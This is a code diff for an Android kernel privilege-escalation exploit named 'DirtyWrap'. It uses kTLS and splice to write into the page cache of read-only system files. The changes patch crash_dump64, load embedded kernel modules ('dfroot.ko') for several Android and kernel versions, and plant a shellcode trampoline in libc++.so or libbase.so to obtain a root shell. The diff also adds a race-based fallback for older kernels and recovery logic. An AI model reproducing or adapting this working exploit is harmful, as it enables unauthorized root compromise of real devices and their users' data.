@@ -29,6 +29,7 @@
 #include <netinet/in.h>
 #include <netinet/tcp.h>
 #include <arpa/inet.h>
+#include "dw_race.h"
 
 #ifndef SOL_TLS
 #define SOL_TLS 282
@@ -53,9 +54,19 @@ struct PatchRestore {
     uint32_t    shell_len;
     char        shell_orig[2048];
     int         valid;
+    int         shell_attempted;
+    int         tramp_attempted;
 };
 
 static struct PatchRestore g_libcxx_r;
+static size_t g_page_size;
+static const char *g_stage = "/data/local/tmp/dwroot";
+static uint8_t *g_helper_orig;
+static size_t g_helper_len;
+static int g_helper_attempted;
+static uint8_t *g_ko_orig;
+static size_t g_ko_len;
+static int g_ko_attempted;
 
 /* ---- process identity guard ------------------------------------------- */
 
@@ -81,39 +92,62 @@ static int preflight_paths(void) {
 
 /* ---- DirtyWrap kTLS state --------------------------------------------- */
 
-static int g_ktls = -1;          // connected loopback TCP socket with TLS_TX
-static int g_sp[2] = {-1, -1};   // socketpair sourcing the 16 filler bytes
+struct DwTransport {
+    int tls;
+    int sp[2];
+};
 
 /* TLS 1.2 AES-GCM-128 crypto_info with an all-zero key (40 bytes).
  * The key never matters - the record is corrupted on purpose. */
 static const uint8_t kCryptoInfo[40] = { 0x03, 0x03, 0x33 };
 
-static int ktls_setup(void) {
-    g_ktls = socket(AF_INET, SOCK_STREAM, 0);
-    if (g_ktls < 0) { printf("socket: %s\n", strerror(errno)); return -1; }
+static void transport_close(struct DwTransport *t) {
+    if (t->tls >= 0) close(t->tls);
+    if (t->sp[0] >= 0) close(t->sp[0]);
+    if (t->sp[1] >= 0) close(t->sp[1]);
+    t->tls = t->sp[0] = t->sp[1] = -1;
+}
+
+static int transport_open(struct DwTransport *t) {
+    struct timeval tv = { .tv_sec = 3, .tv_usec = 0 };
+    t->tls = t->sp[0] = t->sp[1] = -1;
+    t->tls = socket(AF_INET, SOCK_STREAM, 0);
+    if (t->tls < 0) { printf("socket: %s\n", strerror(errno)); return -1; }
+    setsockopt(t->tls, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
+    setsockopt(t->tls, SOL_SOCKET, SO_SNDTIMEO, &tv, sizeof(tv));
 
     struct sockaddr_in addr = {
         .sin_family = AF_INET,
         .sin_addr   = { .s_addr = htonl(INADDR_LOOPBACK) },
         .sin_port   = 0,
     };
-    if (bind(g_ktls, (struct sockaddr *)&addr, sizeof(addr)) < 0 ||
-        getsockname(g_ktls, (struct sockaddr *)&addr, &(socklen_t){sizeof(addr)}) < 0 ||
-        connect(g_ktls, (struct sockaddr *)&addr, sizeof(addr)) < 0) {
-        printf("loopback setup: %s\n", strerror(errno)); return -1;
+    if (bind(t->tls, (struct sockaddr *)&addr, sizeof(addr)) < 0 ||
+        getsockname(t->tls, (struct sockaddr *)&addr, &(socklen_t){sizeof(addr)}) < 0 ||
+        connect(t->tls, (struct sockaddr *)&addr, sizeof(addr)) < 0) {
+        printf("loopback setup: %s\n", strerror(errno)); goto fail;
     }
-    if (setsockopt(g_ktls, SOL_TCP, TCP_ULP, "tls", 4) < 0) {
+    if (setsockopt(t->tls, SOL_TCP, TCP_ULP, "tls", 4) < 0) {
         printf("setsockopt TCP_ULP tls failed (module missing / denied): %s\n",
                strerror(errno));
-        return -1;
+        goto fail;
     }
-    if (setsockopt(g_ktls, SOL_TLS, TLS_TX, kCryptoInfo, sizeof(kCryptoInfo)) < 0) {
-        printf("setsockopt TLS_TX: %s\n", strerror(errno)); return -1;
+    if (setsockopt(t->tls, SOL_TLS, TLS_TX, kCryptoInfo, sizeof(kCryptoInfo)) < 0) {
+        printf("setsockopt TLS_TX: %s\n", strerror(errno)); goto fail;
     }
-    if (socketpair(AF_UNIX, SOCK_STREAM, 0, g_sp) < 0) {
-        printf("socketpair: %s\n", strerror(errno)); return -1;
+    if (socketpair(AF_UNIX, SOCK_STREAM, 0, t->sp) < 0) {
+        printf("socketpair: %s\n", strerror(errno)); goto fail;
     }
     return 0;
+fail:
+    transport_close(t);
+    return -1;
+}
+
+static int ktls_setup(void) {
+    struct DwTransport t;
+    int ret = transport_open(&t);
+    if (ret == 0) transport_close(&t);
+    return ret;
 }
 
 /* ---- crash_dump64 bridge (for vendor_file targets shell cannot read) --- */
@@ -139,7 +173,11 @@ static int spawn_crash_dump(off_t offset, int len, int write_fd, const char *mod
         _exit(1);
     }
     int st = 0;
-    TEMP_FAILURE_RETRY(waitpid(pid, &st, 0));
+    pid_t waited;
+    do {
+        waited = waitpid(pid, &st, 0);
+    } while (waited < 0 && errno == EINTR);
+    if (waited != pid) return -1;
     return st;
 }
 
@@ -194,6 +232,44 @@ static void drop_page_cache(const char *path) {
     }
 }
 
+static int stage_blob_write(const char *name, const void *data, size_t len) {
+    char path[192];
+    snprintf(path, sizeof(path), "%s/%s", g_stage, name);
+    int fd = open(path, O_WRONLY | O_CREAT | O_TRUNC | O_NOFOLLOW | O_CLOEXEC, 0600);
+    if (fd < 0) return -1;
+    size_t done = 0;
+    while (done < len) {
+        ssize_t n = write(fd, (const char *)data + done, len - done);
+        if (n < 0 && errno == EINTR) continue;
+        if (n <= 0) { close(fd); return -1; }
+        done += (size_t)n;
+    }
+    if (fsync(fd) != 0) { close(fd); return -1; }
+    return close(fd);
+}
+
+static int stage_blob_read(const char *name, void *data, size_t len) {
+    char path[192];
+    snprintf(path, sizeof(path), "%s/%s", g_stage, name);
+    int fd = open(path, O_RDONLY | O_NOFOLLOW | O_CLOEXEC);
+    if (fd < 0) return errno == ENOENT ? -1 : -2;
+    size_t done = 0;
+    while (done < len) {
+        ssize_t n = read(fd, (char *)data + done, len - done);
+        if (n < 0 && errno == EINTR) continue;
+        if (n <= 0) { close(fd); return -2; }
+        done += (size_t)n;
+    }
+    close(fd);
+    return 0;
+}
+
+static void stage_blob_remove(const char *name) {
+    char path[192];
+    snprintf(path, sizeof(path), "%s/%s", g_stage, name);
+    unlink(path);
+}
+
 /* ---- DirtyWrap write --------------------------------------------------- */
 
 /* Write len payload bytes into path's page cache starting at foff.
@@ -201,9 +277,20 @@ static void drop_page_cache(const char *path) {
  * use_helper=1: splice via crash_dump64 bridge (vendor_file).
  * Returns 0 on success (verified), -1 on error.
  */
+static int dw_race_crash_dump_fill(void *ctx, off_t off, size_t n, int pipe_w) {
+    (void)ctx;
+    int st = spawn_crash_dump(off, (int)n, pipe_w, NULL);
+    return (st >= 0 && WIFEXITED(st) && WEXITSTATUS(st) == 0) ? 0 : -1;
+}
+
+#define DW_RACE_CHUNK_MAX 15
+#define DW_RACE_ATTEMPTS 500
+
 static int patch_file_dw(const char *path, const char *payload, size_t len,
                          size_t foff, int use_helper) {
     int file_fd = -1;
+    uint8_t *check = NULL;
+    int result = -1;
     if (!use_helper) {
         file_fd = open(path, O_RDONLY);
         if (file_fd < 0) {
@@ -211,95 +298,129 @@ static int patch_file_dw(const char *path, const char *payload, size_t len,
             return -1;
         }
     }
-
+    check = malloc(g_page_size);
+    if (!check) goto done;
     size_t pos = 0;
-    int attempts = 0;
-    int last_errno = 0;
     while (pos < len) {
-        if (++attempts > 400) {
-            printf("patch_file_dw: too many retries at 0x%zx (last errno=%d: %s)\n",
-                   foff + pos, last_errno, strerror(last_errno));
-            if (!use_helper) close(file_fd);
-            return -1;
-        }
         /* never straddle a page boundary */
         size_t n = len - pos;
-        size_t pageleft = 4096 - ((foff + pos) & 4095);
+        size_t pageleft = g_page_size - ((foff + pos) & (g_page_size - 1));
         if (n > pageleft) n = pageleft;
+        int wrote = 0;
+        struct DwTransport t;
+        int pfd[2] = {-1, -1};
+        if (transport_open(&t) == 0) {
+            if (pipe(pfd) == 0) {
+                int ok = 0;
+                if (use_helper) {
+                    int st = spawn_crash_dump((off_t)(foff + pos), (int)n, pfd[1], NULL);
+                    ok = (st >= 0 && WIFEXITED(st) && WEXITSTATUS(st) == 0);
+                } else {
+                    off_t off = (off_t)(foff + pos);
+                    ok = (splice(file_fd, &off, pfd[1], NULL, n, SPLICE_F_MOVE) == (ssize_t)n);
+                }
+                if (ok)
+                    ok = (splice(pfd[0], NULL, t.tls, NULL, n, SPLICE_F_MORE) == (ssize_t)n);
+                if (ok)
+                    ok = (send(t.sp[0], "CCCCCCCCCCCCCCCC", 16, 0) == 16);
+                if (ok)
+                    ok = (splice(t.sp[1], NULL, pfd[1], NULL, 16, 0) == 16);
+                if (ok)
+                    ok = (splice(pfd[0], NULL, t.tls, NULL, 16, SPLICE_F_MORE) == 16);
+                if (ok)
+                    ok = (send(t.tls, payload + pos, n, MSG_MORE) == (ssize_t)n);
+                (void)send(t.tls, "Z", 1, 0);
+                uint8_t drain[4096];
+                (void)recv(t.tls, drain, sizeof(drain), MSG_DONTWAIT);
+                if (ok) {
+                    int vr = use_helper
+                        ? read_vendor_content((off_t)(foff + pos), check, (int)n)
+                        : (pread(file_fd, check, n, (off_t)(foff + pos)) == (ssize_t)n ? 0 : -1);
+                    if (vr == 0 && memcmp(check, payload + pos, n) == 0) {
+                        pos += n;
+                        wrote = 1;
+                    }
+                }
+                close(pfd[0]);
+                close(pfd[1]);
+            }
+            transport_close(&t);
+        }
+        if (wrote) continue;
 
-        int pfd[2];
-        if (pipe(pfd) < 0) { printf("pipe: %s\n", strerror(errno)); goto fail; }
-
-        /* 1. get target file pages into the pipe */
-        int ok = 0;
-        if (use_helper) {
-            int st = spawn_crash_dump((off_t)(foff + pos), (int)n, pfd[1], NULL);
-            ok = (st >= 0 && WIFEXITED(st) && WEXITSTATUS(st) == 0);
-            if (!ok) printf("splice helper failed status=0x%x\n", st);
-        } else {
-            off_t off = (off_t)(foff + pos);
-            ok = (splice(file_fd, &off, pfd[1], NULL, n, SPLICE_F_MOVE) == (ssize_t)n);
-            if (!ok) printf("splice file: %s\n", strerror(errno));
-        }
-        if (ok)
-            /* 2. move file pages into the kTLS record (slot 0), keep open */
-            ok = (splice(pfd[0], NULL, g_ktls, NULL, n, SPLICE_F_MORE) == (ssize_t)n);
-        if (!ok) printf("stage ktls-splice-file n=%zu errno=%s\n", n, strerror(errno));
-        if (ok) {
-            /* 3. 16 TCP-sourced bytes take the tag's room (slot 1) */
-            if (send(g_sp[0], "CCCCCCCCCCCCCCCC", 16, 0) != 16) ok = 0;
-        }
-        if (!ok) printf("stage filler-send errno=%s\n", strerror(errno));
-        if (ok) {
-            off_t null_off = 0; (void)null_off;
-            if (splice(g_sp[1], NULL, pfd[1], NULL, 16, 0) != 16) ok = 0;
-        }
-        if (!ok) printf("stage filler-splice errno=%s\n", strerror(errno));
-        if (ok)
-            ok = (splice(pfd[0], NULL, g_ktls, NULL, 16, SPLICE_F_MORE) == 16);
-        if (!ok) printf("stage ktls-splice-filler errno=%s\n", strerror(errno));
-        if (ok) {
-            /* 4. the wrap: payload lands on slot 0 = file pages */
-            ssize_t sent = send(g_ktls, payload + pos, n, MSG_MORE);
-            if (sent != (ssize_t)n) {
-                last_errno = errno;
-                ok = 0;
+        /* Pre-6.5 kernels lack splice_to_socket(): race a helper send against
+         * the multi-segment splice, in records of at most 15 payload bytes. */
+        size_t seg_end = pos + n;
+        while (pos < seg_end) {
+            size_t r = seg_end - pos;
+            if (r > DW_RACE_CHUNK_MAX) r = DW_RACE_CHUNK_MAX;
+            int chunk_ok = 0;
+            struct DwTransport rt;
+            int rpfd[2] = {-1, -1};
+            int have_transport = 0;
+            struct dw_race_session race_session;
+            int have_session = 0;
+            for (int attempt = 1; attempt <= DW_RACE_ATTEMPTS && !chunk_ok; attempt++) {
+                if (!have_transport) {
+                    if (transport_open(&rt) != 0) continue;
+                    if (pipe(rpfd) < 0) {
+                        transport_close(&rt);
+                        continue;
+                    }
+                    have_transport = 1;
+                }
+                if (!have_session) {
+                    if (dw_race_session_start(&race_session, rt.tls) != 0) {
+                        close(rpfd[0]);
+                        close(rpfd[1]);
+                        rpfd[0] = rpfd[1] = -1;
+                        transport_close(&rt);
+                        have_transport = 0;
+                        continue;
+                    }
+                    have_session = 1;
+                }
+                int rc = dw_race_session_attempt(
+                    &race_session, rt.sp[0], rt.sp[1], rpfd[0], rpfd[1],
+                    (off_t)(foff + pos), (const unsigned char *)payload + pos,
+                    r, use_helper ? dw_race_crash_dump_fill : dw_race_splice_file_fill,
+                    use_helper ? NULL : &file_fd, DW_RACE_DEFAULT_DELAY);
+                if (rc != 0) {
+                    have_session = 0;
+                    close(rpfd[0]);
+                    close(rpfd[1]);
+                    rpfd[0] = rpfd[1] = -1;
+                    transport_close(&rt);
+                    have_transport = 0;
+                    continue;
+                }
+                int vr = use_helper
+                    ? read_vendor_content((off_t)(foff + pos), check, (int)r)
+                    : (pread(file_fd, check, r, (off_t)(foff + pos)) == (ssize_t)r ? 0 : -1);
+                if (vr == 0 && memcmp(check, payload + pos, r) == 0) {
+                    pos += r;
+                    chunk_ok = 1;
+                }
+            }
+            if (have_session) dw_race_session_stop(&race_session);
+            if (have_transport) {
+                close(rpfd[0]);
+                close(rpfd[1]);
+                transport_close(&rt);
+            }
+            if (!chunk_ok) {
+                printf("patch_file_dw: race failed at 0x%zx after %d attempts\n",
+                       foff + pos, DW_RACE_ATTEMPTS);
+                goto done;
             }
         }
-        if (!ok) printf("stage payload-send errno=%s\n", strerror(errno));
-        /* flush the record, drain without blocking */
-        if (send(g_ktls, "Z", 1, 0) < 0) last_errno = errno;
-        uint8_t drain[65536];
-        recv(g_ktls, drain, sizeof(drain), MSG_DONTWAIT);
-        close(pfd[0]); close(pfd[1]);
-        if (!ok) continue;   /* transient (EAGAIN / short splice): rebuild record and retry */
-
-        /* verify */
-        uint8_t check[4096];
-        int vr;
-        if (use_helper)
-            vr = read_vendor_content((off_t)(foff + pos), check, (int)n);
-        else {
-            ssize_t r = pread(file_fd, check, n, (off_t)(foff + pos));
-            vr = (r == (ssize_t)n) ? 0 : -1;
-        }
-        if (vr == 0 && memcmp(check, payload + pos, n) == 0) {
-            pos += n;
-            continue;
-        }
-        last_errno = 0;
-        /* no progress: fresh record next attempt; on a patched kernel this
-         * loops forever up to the retry cap, then reports failure. */
-        if (attempts % 10 == 0)
-            printf("patch_file_dw: retry at 0x%zx (attempt %d)\n", foff + pos, attempts);
     }
-
-    if (!use_helper) close(file_fd);
     printf("patched %zu bytes to %s+0x%zx\n", len, path, foff);
-    return 0;
-fail:
+    result = 0;
+done:
+    free(check);
     if (!use_helper) close(file_fd);
-    return -1;
+    return result;
 }
 
 /* ---- KO and splicehelper blobs ---- */
@@ -310,9 +431,9 @@ extern uint32_t libcxx_len;
 extern char libcxx_first_inst_copy[];
 extern uint32_t libcxx_ko_target_off;
 extern uint32_t libcxx_mutex_off;
+extern uint32_t libcxx_fail_off;
 
 static char g_run_tag[24];   /* unique per-run marker suffix, e.g. "31415" */
-static const char *g_stage = "/data/local/tmp/dwroot";  /* overridable via argv[1] */
 
 asm(
     ".section .rodata\n"
@@ -322,6 +443,8 @@ asm(
     "dfroot_ko_13_5_10_start:\n.incbin \"ko/dfroot-android13-5.10.ko\"\ndfroot_ko_13_5_10_end:\n"
     ".global dfroot_ko_13_5_15_start\n.global dfroot_ko_13_5_15_end\n"
     "dfroot_ko_13_5_15_start:\n.incbin \"ko/dfroot-android13-5.15.ko\"\ndfroot_ko_13_5_15_end:\n"
+    ".global dfroot_ko_13_6_1_start\n.global dfroot_ko_13_6_1_end\n"
+    "dfroot_ko_13_6_1_start:\n.incbin \"ko/dfroot-android13-6.1.ko\"\ndfroot_ko_13_6_1_end:\n"
     ".global dfroot_ko_14_5_15_start\n.global dfroot_ko_14_5_15_end\n"
     "dfroot_ko_14_5_15_start:\n.incbin \"ko/dfroot-android14-5.15.ko\"\ndfroot_ko_14_5_15_end:\n"
     ".global dfroot_ko_14_6_1_start\n.global dfroot_ko_14_6_1_end\n"
@@ -343,6 +466,7 @@ asm(
 extern char dfroot_ko_12_5_10_start[], dfroot_ko_12_5_10_end[];
 extern char dfroot_ko_13_5_10_start[], dfroot_ko_13_5_10_end[];
 extern char dfroot_ko_13_5_15_start[], dfroot_ko_13_5_15_end[];
+extern char dfroot_ko_13_6_1_start[],  dfroot_ko_13_6_1_end[];
 extern char dfroot_ko_14_5_15_start[], dfroot_ko_14_5_15_end[];
 extern char dfroot_ko_14_6_1_start[],  dfroot_ko_14_6_1_end[];
 extern char dfroot_ko_15_6_6_start[],  dfroot_ko_15_6_6_end[];
@@ -357,6 +481,7 @@ static const struct KoImage *select_ko_image(int andr, int major, int minor) {
         {12, 5, 10, dfroot_ko_12_5_10_start, dfroot_ko_12_5_10_end},
         {13, 5, 10, dfroot_ko_13_5_10_start, dfroot_ko_13_5_10_end},
         {13, 5, 15, dfroot_ko_13_5_15_start, dfroot_ko_13_5_15_end},
+        {13, 6,  1, dfroot_ko_13_6_1_start,  dfroot_ko_13_6_1_end},
         {14, 5, 15, dfroot_ko_14_5_15_start, dfroot_ko_14_5_15_end},
         {14, 6,  1, dfroot_ko_14_6_1_start,  dfroot_ko_14_6_1_end},
         {15, 6,  6, dfroot_ko_15_6_6_start,  dfroot_ko_15_6_6_end},
@@ -397,21 +522,29 @@ static int read_device_versions(int *andr, int *major, int *minor) {
  * vulnerability check: if verification fails the device is not vulnerable. */
 static int patch_helper(void) {
     size_t len = (size_t)(splice_helper_end - splice_helper_start);
+    g_helper_orig = malloc(len);
+    if (!g_helper_orig) return -1;
+    int ofd = open(kCrashDump, O_RDONLY);
+    int recovery_state = stage_blob_read("crash_dump.orig", g_helper_orig, len);
+    if (recovery_state == -1) {
+        if (ofd < 0 || pread(ofd, g_helper_orig, len, 0) != (ssize_t)len ||
+            stage_blob_write("crash_dump.orig", g_helper_orig, len) != 0) {
+            if (ofd >= 0) close(ofd);
+            printf("patch: cannot save crash_dump64 original bytes\n");
+            return -1;
+        }
+    } else if (recovery_state != 0) {
+        if (ofd >= 0) close(ofd);
+        printf("patch: crash_dump recovery blob is truncated or unreadable\n");
+        return -1;
+    }
+    close(ofd);
+    g_helper_len = len;
+    g_helper_attempted = 1;
     printf("patch: crash_dump64 <- splicehelper (%zu bytes)\n", len);
     int ret = patch_file_dw(kCrashDump, splice_helper_start, len, 0, 0);
     if (ret) { printf("patch: crash_dump64 patch failed: %d\n", ret); return ret; }
 
-    uint8_t verify[16];
-    int vfd = open(kCrashDump, O_RDONLY);
-    if (vfd >= 0) {
-        ssize_t n = pread(vfd, verify, 16, 16);
-        close(vfd);
-        if (n == 16 && memcmp(verify, splice_helper_start + 16, 16) != 0) {
-            printf("patch: crash_dump64 verification failed\n");
-            printf("patch: DEVICE NOT VULNERABLE\n");
-            return -1;
-        }
-    }
     return 0;
 }
 
@@ -428,28 +561,107 @@ static int patch_ko(void) {
              ko->android_release, ko->kver_major, ko->kver_minor);
 
     size_t len = (size_t)(ko->end - ko->start);
+    char recorded_target[64] = {0};
+    int target_state = stage_blob_read("vendor.target", recorded_target,
+                                       sizeof(recorded_target));
+    if (target_state == 0) {
+        if (!memchr(recorded_target, '\0', sizeof(recorded_target)) ||
+            strcmp(recorded_target, libcxx_ko_target) != 0) {
+            printf("patch: recovery snapshot belongs to a different vendor carrier\n");
+            return -1;
+        }
+    } else if (target_state == -1) {
+        char recovery_path[192];
+        snprintf(recovery_path, sizeof(recovery_path), "%s/vendor.orig", g_stage);
+        if (access(recovery_path, F_OK) == 0) {
+            printf("patch: vendor original exists without a valid target identity\n");
+            return -1;
+        }
+        if (stage_blob_write("vendor.target", libcxx_ko_target,
+                             sizeof(recorded_target)) != 0) return -1;
+    } else {
+        printf("patch: vendor target recovery record is invalid\n");
+        return -1;
+    }
+    g_ko_orig = malloc(len);
+    if (!g_ko_orig) return -1;
+    int vendor_state = stage_blob_read("vendor.orig", g_ko_orig, len);
+    if (vendor_state == -1) {
+        for (size_t pos = 0; pos < len;) {
+            size_t chunk = len - pos;
+            if (chunk > 4096) chunk = 4096;
+            if (read_vendor_content((off_t)pos, g_ko_orig + pos, (int)chunk) != 0) {
+                printf("patch: cannot save vendor carrier original bytes\n");
+                return -1;
+            }
+            pos += chunk;
+        }
+    } else if (vendor_state != 0) {
+        printf("patch: vendor recovery blob is truncated or unreadable\n");
+        return -1;
+    }
+    if (stage_blob_write("vendor.orig", g_ko_orig, len) != 0) return -1;
+    g_ko_len = len;
+    g_ko_attempted = 1;
     printf("patch: %s <- dfroot.ko (%zu bytes)\n", libcxx_ko_target, len);
     int ret = patch_file_dw(libcxx_ko_target, ko->start, len, 0, 1);
     if (ret) printf("patch: %s patch failed: %d\n", libcxx_ko_target, ret);
     return ret;
 }
 
-static void cleanup(void) {
+static int cleanup(void) {
+    int failed = 0;
+    int trampoline_safe = !g_libcxx_r.tramp_attempted;
+    int vendor_safe = !g_ko_attempted;
     if (g_libcxx_r.valid) {
         printf("\n=== cleanup ===\n");
-        printf("restoring trampoline in %s\n", g_libcxx_r.lib);
-        patch_file_dw(g_libcxx_r.lib, (char *)g_libcxx_r.tramp_orig, 16,
-                      (size_t)g_libcxx_r.tramp_off, 0);
-        printf("restoring shellcode in %s\n", g_libcxx_r.lib);
-        patch_file_dw(g_libcxx_r.lib, g_libcxx_r.shell_orig, g_libcxx_r.shell_len,
-                      (size_t)g_libcxx_r.shell_off, 0);
+        if (g_libcxx_r.tramp_attempted) {
+            printf("restoring trampoline in %s\n", g_libcxx_r.lib);
+            if (patch_file_dw(g_libcxx_r.lib, (char *)g_libcxx_r.tramp_orig, 16,
+                              (size_t)g_libcxx_r.tramp_off, 0) == 0) {
+                trampoline_safe = 1;
+                stage_blob_remove("hook_tramp.orig");
+            } else failed = 1;
+        }
+        /* Never remove the branch target while a live branch may still point
+         * at it. If trampoline restoration failed, retain the shellcode. */
+        if (g_libcxx_r.shell_attempted && trampoline_safe) {
+            printf("restoring shellcode in %s\n", g_libcxx_r.lib);
+            if (patch_file_dw(g_libcxx_r.lib, g_libcxx_r.shell_orig, g_libcxx_r.shell_len,
+                              (size_t)g_libcxx_r.shell_off, 0) == 0)
+                stage_blob_remove("hook_shell.orig");
+            else failed = 1;
+        }
     }
-    /* Best-effort cleanup, same idea as LSPrivilege's fadvise_drop(): page-cache
-     * patches to these two targets have no byte-level restore path. Reboot is
-     * still the authoritative cleanup and drops every page-cache patch. */
-    drop_page_cache(kCrashDump);
-    if (libcxx_ko_target)
+    /* The vendor carrier still needs the patched crash_dump bridge. Restore it
+     * before restoring crash_dump64 itself. */
+    if (g_ko_attempted && g_ko_orig && libcxx_ko_target) {
+        printf("restoring vendor carrier in %s\n", libcxx_ko_target);
+        if (patch_file_dw(libcxx_ko_target, (char *)g_ko_orig, g_ko_len, 0, 1) == 0) {
+            vendor_safe = 1;
+            stage_blob_remove("vendor.orig");
+            stage_blob_remove("vendor.target");
+        } else failed = 1;
+    }
+    if (g_helper_attempted && g_helper_orig && vendor_safe) {
+        printf("restoring %s\n", kCrashDump);
+        if (patch_file_dw(kCrashDump, (char *)g_helper_orig, g_helper_len, 0, 0) == 0)
+            stage_blob_remove("crash_dump.orig");
+        else failed = 1;
+    }
+    if (vendor_safe) {
+        drop_page_cache(kCrashDump);
+    }
+    if (vendor_safe && libcxx_ko_target)
         drop_page_cache(libcxx_ko_target);
+    free(g_helper_orig);
+    free(g_ko_orig);
+    g_helper_orig = NULL;
+    g_ko_orig = NULL;
+    if (failed)
+        printf("cleanup: ERROR - recovery originals retained under %s; reboot or retry recovery\n",
+               g_stage);
+    return failed ? -1 : 0;
 }
 
 int find_hook_target(const char *lib, const char *sym,
@@ -461,6 +673,12 @@ static int patch_hook(const char *lib, const char *sym,
                       char *first_inst_copy, struct PatchRestore *restore) {
     const uint32_t BRANCH = 0x14000000;
     uint32_t start_delta = (uint32_t)(stage_start - stage_data);
+    if (stage_len < 4 || first_inst_copy < stage_data ||
+        first_inst_copy + 4 > stage_data + stage_len ||
+        start_delta > stage_len - 4) {
+        printf("invalid shellcode layout\n");
+        return -1;
+    }
 
     size_t padded = ((size_t)stage_len + 15u) & ~(size_t)15u;
     if (padded > sizeof(restore->shell_orig)) {
@@ -481,7 +699,17 @@ static int patch_hook(const char *lib, const char *sym,
     }
     printf("Found: hook=0x%lx shellcode=0x%lx len=%zu\n", hook_off, shell_off, padded);
 
-    uint32_t hook_insn = BRANCH | (((shell_off + start_delta - hook_off) >> 2) & 0x3ffffff);
+    int64_t branch_delta = (int64_t)(shell_off + start_delta) - (int64_t)hook_off;
+    int64_t return_delta = (int64_t)(hook_off + 4) -
+                           (int64_t)(shell_off + stage_len - 4);
+    if ((hook_off & 3) || (shell_off & 3) || (branch_delta & 3) ||
+        (return_delta & 3) || branch_delta < -(1LL << 27) ||
+        branch_delta >= (1LL << 27) || return_delta < -(1LL << 27) ||
+        return_delta >= (1LL << 27)) {
+        printf("shellcode branch target is misaligned or outside +/-128MiB\n");
+        return -1;
+    }
+    uint32_t hook_insn = BRANCH | (((uint32_t)(branch_delta >> 2)) & 0x03ffffff);
 
     if (first_insn == hook_insn) {
         /* We cannot prove this is our payload (a stale patch from another
@@ -489,8 +717,7 @@ static int patch_hook(const char *lib, const char *sym,
         printf("%s already has a branch at the hook site; refusing to stack a second hook\n", lib);
         return -1;
     }
-    uint32_t jmpback = BRANCH |
-        (((hook_off + 4) - (shell_off + stage_len - 4)) >> 2 & 0x3ffffff);
+    uint32_t jmpback = BRANCH | (((uint32_t)(return_delta >> 2)) & 0x03ffffff);
     char *buf = calloc(1, padded);
     if (!buf) return -1;
     memcpy(buf, stage_data, stage_len);
@@ -520,6 +747,18 @@ static int patch_hook(const char *lib, const char *sym,
     }
     close(fd);
     if (!ok) { free(buf); return -1; }
+    int shell_recovery = stage_blob_read("hook_shell.orig", restore->shell_orig, padded);
+    int tramp_recovery = stage_blob_read("hook_tramp.orig", tramp_blk, 16);
+    if (shell_recovery != tramp_recovery || shell_recovery == -2) {
+        printf("patch: hook recovery blobs are incomplete or unreadable\n");
+        free(buf); return -1;
+    }
+    if ((shell_recovery == -1 &&
+         stage_blob_write("hook_shell.orig", restore->shell_orig, padded) != 0) ||
+        (tramp_recovery == -1 &&
+         stage_blob_write("hook_tramp.orig", tramp_blk, 16) != 0)) {
+        free(buf); return -1;
+    }
     memcpy(restore->tramp_orig, tramp_blk, 16);
     memcpy(&tramp_blk[tramp_pos], &hook_insn, 4);
 
@@ -531,12 +770,14 @@ static int patch_hook(const char *lib, const char *sym,
     restore->valid         = 1;
 
     printf("patch: %s <- shellcode (%zu bytes)\n", lib, padded);
+    restore->shell_attempted = 1;
     int ret = patch_file_dw(lib, buf, padded, shell_off, 0);
     free(buf);
     if (ret) { printf("patch: %s shellcode patch failed: %d\n", lib, ret); return ret; }
 
     printf("patch: %s <- trampoline (16 bytes @ %#llx, word +%u)\n",
            lib, (unsigned long long)tramp_aligned, tramp_pos);
+    restore->tramp_attempted = 1;
     int ret2 = patch_file_dw(lib, (char *)tramp_blk, 16, (size_t)tramp_aligned, 0);
     if (ret2) printf("patch: %s trampoline patch failed: %d\n", lib, ret2);
     return ret2;
@@ -572,6 +813,12 @@ static const char *detect_ko_target(void) {
 
 static int setup(void) {
     if (preflight_paths() != 0) return 2;
+    long ps = sysconf(_SC_PAGESIZE);
+    if (ps != 4096) {
+        printf("preflight: unsupported page size %ld (this chain currently requires 4K)\n", ps);
+        return 2;
+    }
+    g_page_size = (size_t)ps;
     {
         /* All kernel-side markers are shared flat /dev files. Give each run
          * a unique tag (pid alone can repeat after a reboot) so stale
@@ -604,6 +851,8 @@ static int setup(void) {
     snprintf(mutex_path, 16, "/dev/df%s", g_run_tag);
     if (access(mutex_path, F_OK) == 0)
         unlink(mutex_path); /* stale mutex from an old run/boot blocks O_EXCL */
+    char *fail_marker = libcxx_data + libcxx_fail_off;
+    snprintf(fail_marker, 32, "/dev/dwfail%s", g_run_tag);
 
     /* tell bootstrap which completion marker to create */
     char conf_path[160];
@@ -612,11 +861,16 @@ static int setup(void) {
     if (cfd >= 0) {
         char line[64];
         int n = snprintf(line, sizeof(line), "run_id=%s\n", g_run_tag);
-        write(cfd, line, (size_t)n);
+        if (n < 0 || n >= (int)sizeof(line) ||
+            write(cfd, line, (size_t)n) != n) {
+            close(cfd);
+            printf("ERROR: cannot write run_id to %s\n", conf_path);
+            return 2;
+        }
         close(cfd);
     } else {
-        printf("warning: cannot append run_id to %s: %s (only affects completion markers)\n",
-               conf_path, strerror(errno));
+        printf("ERROR: cannot append run_id to %s: %s\n", conf_path, strerror(errno));
+        return 2;
     }
 
     printf("=== setup ===\n");
@@ -648,6 +902,24 @@ static int exploit(void) {
     printf("\n=== exploit (patching files) ===\n");
 
     int rc = 3;
+    int andr = 0, major = 0, minor = 0;
+    if (read_device_versions(&andr, &major, &minor) != 0 ||
+        !select_ko_image(andr, major, minor)) {
+        printf("preflight: no exact KO image for this KMI; no files were patched\n");
+        goto done;
+    }
+    size_t padded = ((size_t)libcxx_len + 15u) & ~(size_t)15u;
+    uint64_t pre_hook, pre_shell;
+    uint32_t pre_insn;
+    if (find_hook_target("/system/lib64/libc++.so",
+                         "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
+                         &pre_hook, &pre_shell, &pre_insn, padded) != 0 &&
+        find_hook_target("/system/lib64/libbase.so",
+                         "_ZN7android4base10LogMessageD1Ev",
+                         &pre_hook, &pre_shell, &pre_insn, padded) != 0) {
+        printf("preflight: no usable hook/code cave; no files were patched\n");
+        goto done;
+    }
     if (patch_helper()) goto done;
     if (patch_ko()) goto done;
     int hook_rc = patch_hook("/system/lib64/libc++.so",
@@ -688,7 +960,7 @@ static int exploit(void) {
         { "/dev/sh_ok", "root-sh: shell exec works",                        -1 },
         { "/dev/rootsh_seen", "root.sh: found by bootstrap",                -1 },
         { "/dev/rootsh_ran", "root.sh: script body executed",               -1 },
-        { "/dev/dfm6",  "ksud start: SUCCESS",                               0 },
